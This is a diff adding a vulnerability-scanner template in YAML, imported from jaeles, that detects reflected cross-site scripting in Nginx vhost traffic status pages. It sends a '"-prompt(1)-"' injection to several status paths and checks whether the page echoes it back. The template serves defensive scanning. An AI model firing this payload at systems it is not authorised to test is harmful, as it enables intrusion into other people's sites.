@@ -1,0 +1,33 @@
+id: jaeles-nginx-vhost-xss-01
+name: Nginx Vhost RXSS
+severity: medium
+tags:
+- common
+- xss
+- jaeles
+info:
+  imported-from: jaeles
+requests:
+- method: GET
+  path:
+  - /{{stats}}"-prompt(1)-"
+  headers:
+    User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_1) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/80.0.3984.0 Safari/537.36
+  attack: batteringram
+  payloads:
+    stats:
+    - nginx-status.html
+    - status.html
+    - _zstats
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: dsl
+    dsl:
+    - (contains(header, "nginx vhost traffic") || contains(body, "nginx vhost traffic"))
+  - type: dsl
+    dsl:
+    - (contains(header, "-prompt(1)-") || contains(body, "-prompt(1)-"))
